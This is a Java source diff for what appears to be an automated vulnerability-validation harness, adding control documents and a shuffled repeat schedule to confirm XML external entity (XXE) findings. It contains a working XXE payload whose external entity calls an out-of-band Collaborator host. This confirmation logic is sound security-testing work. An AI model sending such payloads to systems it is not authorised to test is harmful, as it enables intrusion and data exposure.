@@ -1,11 +1,20 @@
 package com.harness.llm.logic;
 
+import java.util.ArrayList;
+import java.util.Collections;
+import java.util.List;
+import java.util.Random;
 import java.util.regex.Pattern;
 
 /**
- * xxe_validation's target check and payload. ValidationExecutor sends the
+ * xxe_validation's target check and payloads. ValidationExecutor sends the
  * payload with a Burp Collaborator host (active mode only) and posts the
  * payload id and the interactions Collaborator returned; the harness judges.
+ *
+ * An interaction is only the start: an endpoint that fetches any address it
+ * finds in a text calls the payload's too. So the payload and two documents
+ * with the same address and no external entity are then sent as often, in a
+ * random order, each with a host of its own (closingOrder).
  */
 public final class XxeCollaboratorLogic {
 
@@ -46,5 +55,48 @@ public final class XxeCollaboratorLogic {
         return "<?xml version=\"1.0\"?>\n"
                 + "<!DOCTYPE harness [<!ENTITY xxe SYSTEM \"http://" + collaboratorHost + "/xxe\">]>\n"
                 + "<harness>&xxe;</harness>";
+    }
+
+    /** The same document with the address as the plain text of an internal entity. */
+    public static String buildPlainEntity(String collaboratorHost) {
+        return buildPayload(collaboratorHost).replace("ENTITY xxe SYSTEM ", "ENTITY xxe        ");
+    }
+
+    /** The same words around the address inside a comment of the document type. */
+    public static String buildComment(String collaboratorHost) {
+        return "<?xml version=\"1.0\"?>\n"
+                + "<!DOCTYPE harness [<!--TITY xxe SYSTEM \"http://" + collaboratorHost + "/xxe\">-->]>\n"
+                + "<harness>xxe</harness>";
+    }
+
+    /** One request of the closing proof. */
+    public enum Document {
+        ENTITY, PLAIN_ENTITY, COMMENT;
+
+        public boolean isControl() { return this != ENTITY; }
+
+        public String build(String collaboratorHost) {
+            return switch (this) {
+                case ENTITY -> buildPayload(collaboratorHost);
+                case PLAIN_ENTITY -> buildPlainEntity(collaboratorHost);
+                case COMMENT -> buildComment(collaboratorHost);
+            };
+        }
+    }
+
+    /** How often each side is repeated: 8 for a read, 3 for a request that may write. */
+    public static int repeats(String method) {
+        return "GET".equalsIgnoreCase(method) || "HEAD".equalsIgnoreCase(method) ? 8 : 3;
+    }
+
+    /** `repeats` times the payload and as many controls, the two kinds in turn, shuffled together. */
+    public static List<Document> closingOrder(int repeats, Random random) {
+        List<Document> order = new ArrayList<>();
+        for (int i = 0; i < repeats; i++) {
+            order.add(Document.ENTITY);
+            order.add(i % 2 == 0 ? Document.PLAIN_ENTITY : Document.COMMENT);
+        }
+        Collections.shuffle(order, random);
+        return order;
     }
 }
